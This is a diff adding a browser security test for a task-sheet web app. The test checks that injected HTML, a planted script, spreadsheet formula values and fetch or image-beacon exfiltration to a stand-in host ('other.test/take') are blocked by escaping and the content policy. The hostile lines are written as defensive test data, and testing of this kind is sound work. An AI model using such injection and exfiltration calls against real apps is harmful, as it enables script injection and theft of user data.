@@ -136,6 +136,13 @@ class Sheet {
     await p.locator('#main .row', { hasText: 'onerror' }).first().locator('[data-a="open"]').first().click(); await p.waitForTimeout(200);
     same(await p.evaluate(() => [window.hacked === undefined, document.querySelectorAll('img').length]), [true, 0], 'code in a title, place, label, note or reason is shown as text and never runs');
     s.sb.cals[''].createEvent('=HYPERLINK("https://other.test")', new Date(), new Date(Date.now() + 36e5)); await p.evaluate(() => { S.ui.detail = ''; }); await add(p, '=1+1'); await send(p); same(s.task('=1+1') && s.task('=1+1').Title, '=1+1', 'a title that starts with an equals sign stays text in the sheet');
+    // Suppose the escaping failed one day: the policy still stops the code, and stops the tasks leaving the device.
+    const r = await cx.newPage(); await r.goto(APP); await idle(r);
+    same(await r.evaluate(async x => {
+      document.querySelector('#app').insertAdjacentHTML('beforeend', x); const el = document.createElement('script'); el.textContent = 'window.hacked = 1'; document.body.append(el);
+      const sent = await fetch('https://other.test/take?t=1', { mode: 'no-cors' }).then(() => 'sent', () => 'blocked'); new Image().src = 'https://other.test/take?t=2';
+      await new Promise(f => setTimeout(f, 300)); return [window.hacked === undefined, sent];
+    }, bad), [true, 'blocked'], 'injected code does not run, and nothing can be sent to another site'); same(ctl.strays.filter(x => /^other\.test\/take/.test(x)), [], 'the other site received nothing'); await r.close();
     const q = await cx.newPage(); await q.goto('https://other.test/frame.html'); await q.waitForTimeout(400); ok(await q.frames()[1].evaluate(() => !document.querySelector('#app .row, #app .hdr') && !/Task/.test(document.body.textContent)), 'inside another site’s page the app shows no task');
     await q.goto('https://app.test/frame.html'); await q.frames()[1].waitForFunction(() => typeof S === 'object' && !S.busy); same(await q.frames()[1].evaluate(() => [document.documentElement.classList.contains('embed'), S.tasks.length]), [true, 2], 'inside a page of its own site it runs');
     await cx.close();
